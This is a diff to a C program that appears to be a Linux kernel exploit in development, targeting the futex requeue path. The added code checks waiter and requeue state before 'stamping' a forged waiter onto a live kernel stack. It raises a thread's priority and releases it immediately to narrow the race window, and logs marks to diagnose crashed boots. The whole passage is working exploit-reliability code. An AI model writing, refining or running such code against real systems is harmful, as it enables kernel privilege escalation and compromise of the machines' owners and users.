@@ -1996,6 +1996,47 @@ int main(int argc, char **argv)
            g_t2_ret, g_t2_ret ? strerror(-g_t2_ret) : "ok");
 
     mark("t2-gone");
+    /* Fail closed before stamping if the requeue/waiter state is not exactly
+     * the state the trigger geometry expects. */
+    if (r2 != 1 || g_w_ret != 0 || g_t2_ret != -110 || g_t1_done != 0) {
+        printf("[!] pre-stamp state mismatch r2=%d w_ret=%d t2_ret=%d t1_done=%d\n",
+               r2, g_w_ret, g_t2_ret, g_t1_done);
+        mark("prestamp-check-failed");
+        return 2;
+    }
+    {
+        int fast_release = (g_probe == 27 || g_probe == 18 ||
+                            g_probe == 96 || g_probe == 97);
+        if (fast_release) {
+            /* The forged waiter sits on W's live kernel stack. Do every
+             * logging/priority syscall BEFORE the stamp, then release H_B
+             * immediately when W reports completion: no printf/mark/fsync or
+             * other kernel work may widen the interrupt window on W. */
+            int pr;
+            errno = 0;
+            pr = setpriority(PRIO_PROCESS, (id_t)g_tid_hb, -10);
+            if (pr != 0) {
+                printf("[!] setpriority(H_B,-10) failed errno=%d\n", errno);
+                mark("priority-check-failed");
+                return 2;
+            }
+            printf("[+] pre-stamp checks passed; H_B priority raised; releasing immediately after stamp\n");
+            mark("pre-trigger");
+            g_stamp_go = 1;
+            __sync_synchronize();
+            if (!waitms(&g_w_stamped, 3000)) {
+                printf("[!] W did not stamp\n");
+                mark("stamp-timeout");
+                return 2;
+            }
+            if (g_stamp_ret != -99) {
+                printf("[!] stamp result mismatch ret=%d - not releasing H_B\n", g_stamp_ret);
+                mark("stamp-check-failed");
+                return 2;
+            }
+            g_hb_go = 1;
+            __sync_synchronize();
+        } else {
     g_stamp_go = 1;
     __sync_synchronize();
     if (!waitms(&g_w_stamped, 3000)) { printf("[!] W did not stamp\n"); return 2; }
@@ -2032,6 +2073,8 @@ int main(int argc, char **argv)
     /* Durable boundary after releasing H_B: on a failed boot its presence or
      * absence separates an immediate wakeup/chainwalk crash from a later one. */
     mark("post-go");
+        }
+    }
     if (g_probe == 22 || g_probe == 23 || g_probe == 24 || g_probe == 25 || g_probe == 26) {
         /* the last value visible to the watcher is the last syscall that made it */
         mark("L0");
